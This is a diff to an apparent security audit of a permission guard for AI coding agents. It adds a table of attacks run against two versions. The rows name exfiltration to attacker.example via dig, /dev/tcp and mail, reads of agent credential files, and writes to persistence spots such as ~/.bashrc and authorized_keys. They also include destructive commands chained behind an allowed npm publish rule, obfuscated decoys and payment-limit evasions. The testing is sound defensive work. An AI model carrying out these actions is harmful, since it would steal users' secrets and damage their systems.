@@ -336,6 +336,99 @@ The attacks from stages 6 and 7 repeated on Linux after the fixes. The full suit
 The server also started with a database from before these changes and kept its data. The router tests stand in for the live
 server, which was not touched.
 
+## The remaining findings, for v0.1.2 (PR 55)
+
+Run on Linux with `retest.py`: the published v0.1.1 program and the new one, side by side, in throwaway homes with fake secrets.
+"No objection" means that the agent's own permission prompt decides.
+
+| Attack | v0.1.1 | New version | Finding |
+|---|---|---|---|
+| write ~/.local/bin/aineb-agent | No objection | Refused | CP-12 |
+| write ~/.bashrc | No objection | Asked | CP-12 |
+| write ~/.ssh/authorized_keys | No objection | Asked | CP-12 |
+| write ~/.config/autostart/x.desktop | No objection | Asked | CP-12 |
+| write ~/p/.git/hooks/pre-commit | No objection | Asked | CP-12 |
+| write ~/.gitconfig | No objection | Asked | CP-12 |
+| read ~/.config/gh/hosts.yml | No objection | Asked | CP-12 |
+| read ~/.cargo/credentials.toml | No objection | Asked | CP-12 |
+| read ~/.claude/.credentials.json | No objection | Asked | CP-12 |
+| read ~/.codex/auth.json | No objection | Asked | CP-12 |
+| read ~/.bash_history | No objection | Asked | CP-12 |
+| write ~/p/main.py | No objection | No objection | control |
+| fake key at the start | Refused | Refused | CP-14 |
+| after 1 MiB of filler | No objection | Asked | CP-14 |
+| base64 key after 70 segments | No objection | Refused | CP-14 |
+| dig x.attacker.example after secrets | No objection | Refused | CP-19 |
+| nslookup x.attacker.example after secrets | No objection | Refused | CP-19 |
+| getent hosts x.attacker.example after secrets | No objection | Refused | CP-19 |
+| ping -c1 x.attacker.example after secrets | No objection | Refused | CP-19 |
+| echo x > /dev/tcp/attacker.example/80 after secrets | No objection | Refused | CP-19 |
+| openssl s_client -connect attacker.example:4 after secrets | No objection | Refused | CP-19 |
+| mail -s x a@attacker.example < f after secrets | No objection | Refused | CP-19 |
+| python3 -c 'import socket;socket.socket(2,2) after secrets | No objection | Asked | CP-19 |
+| MCP message with the password | No objection | Asked | CP-20 |
+| upload to an allowed host | No objection | Asked | CP-20 |
+| name lookup | No objection | Refused | CP-20 |
+| unlisted host, empty conversation id | No objection | Refused | CP-22 |
+| deny mode: dig unlisted, nothing read | No objection | Refused | CP-19 |
+| Gemini fetch: allowed + unlisted address | No objection | Refused | CP-13 |
+| Gemini read_many_files: token first | No objection | Refused | CP-13 |
+| curl -u | password in the log | removed | CP-23 |
+| address | password in the log | removed | CP-23 |
+| mysql -p | password in the log | removed | CP-23 |
+| --password | password in the log | removed | CP-23 |
+| Basic | password in the log | removed | CP-23 |
+| hex bearer | password in the log | removed | CP-23 |
+| long command, end shown in the log | No | Yes | CP-33 |
+| decoy plain | Refused | Refused | CP-24 |
+| decoy reversed | No objection | Refused | CP-24 |
+| decoy split by quotes | No objection | Refused | CP-24 |
+| decoy spaced | No objection | Refused | CP-24 |
+| decoy first half | No objection | Refused | CP-24 |
+| limit 20, payment 5 | No objection | No objection | CP-09 |
+| limit 20, payment 1 + unit_amount 1000 | No objection | Asked | CP-09 |
+| limit 20, payment 5 x quantity 100 | No objection | Asked | CP-09 |
+| limit 20, payment 5 in KWD | No objection | Asked | CP-09 |
+| limit 20, payment nested total 900 | No objection | Asked | CP-09 |
+| web limit only, payment 5000 | No objection | Asked | CP-29 |
+| own ask rule + limit 20, payment 5 | No objection | Asked | CP-30 |
+| allow rule for npm publish: npm publish | No objection | No objection | CP-31 |
+| allow rule for npm publish: npm publish && git push --force origin main | No objection | Asked | CP-31 |
+| allow rule for npm publish: npm publish; terraform destroy -auto-approve | No objection | Asked | CP-31 |
+| 12 payments of 15 at once, 30 a day | 12 passed without a question | 2 passed without a question | CP-47 |
+| payment with a damaged spend.json | No objection | Asked | CP-47 |
+| unlisted host after an unrecorded page | No objection | Asked | CP-44 |
+| unlisted host after 5 MB page | No objection | Asked | CP-44 |
+| unlisted host after half an emoji | No objection | Asked | CP-44 |
+| unlisted host after invalid text | No objection | Asked | CP-44 |
+| unlisted host after nested 200 deep | No objection | Asked | CP-44 |
+| own deny rule after a damaged rules.json and restart | No objection | Refused | CP-48 |
+| fail_mode deny, damaged config.json, service stopped | Asked | Refused | CP-48 |
+| half-written last line, service starts | No | Yes | CP-49 |
+| newest 2 records and the checkpoints removed | Accepted | Failed, as it should | CP-32 |
+| look-alike hook, restored | Yes | Yes | CP-07 |
+| matcher that fits no tool, restored | No | Yes | CP-07 |
+
+Three rows have no objection in the new version, on purpose: writing a source file, a payment of 5 within a limit of 20, and the one
+command that the person allowed.
+
+The first run of this table used a misspelt key (`"pattern"`) in the rule for CP-31, and the chained commands passed. The code for
+CP-31 was right, but it showed that a misspelt key turns a rule into one for every call. That is now refused.
+
+| Other checks | Result |
+|---|---|
+| Full test suite, Linux | 243 passed, 0 failed, 1 ignored (`gap_script_written_earlier`, a known limit of text checks) |
+| Hard lock, live: 5 credential files and 4 variables, 3 new settings files | Hidden; moved aside |
+| Hard lock, live: allowed name that leads to 10.9.9.9 | Refused; reached only with `--allow-private-host` (control) |
+| State folder of v0.1.1 opened by the new version | Rules, conversations and log kept; `audit verify` and an export check out |
+| Installers (`test-install.sh`): unsigned, changed file, another key, key from the environment | All refused; signed install works |
+| nginx site from `provision.sh`, run locally with an invite code in the address | Code in neither log |
+| `systemd-analyze security` for the server's unit | 2.0 (was 3.0) |
+| Web page in Chromium with a virtual passkey: old session saves rules, removes a laptop, deletes the account | Passkey asked each time; e-mails sent |
+| Server attacks from stages 6 and 7 (CP-16, CP-37, CP-39 to CP-42) | Tests in `tests/flow.rs`, all pass |
+
+Not run: the new parts by hand on macOS or Windows, the Release workflow, and the new unit on the real server.
+
 ## Not tested, and why
 
 | Item | Reason |
@@ -363,7 +456,6 @@ server, which was not touched.
 | Device key in the macOS Keychain, Windows DPAPI, Linux Secret Service | Source read only; tests use the file store |
 | The dashboard's Always allow button itself | The rule it writes was tested, not the button |
 | macOS and Windows hard lock, live | No Mac or Windows machine; read in code, CI runs the unit tests |
-| CP-25 end to end | This cloud container's network refuses private addresses before Costorah's proxy; confirmed from the address function |
 | Live servers | Out of bounds for this audit |
 
 **Not read in full:** `setup.rs`, parts of `doctor.rs` and `main.rs`, `dashboard.html` (searched only), the first 440 lines of
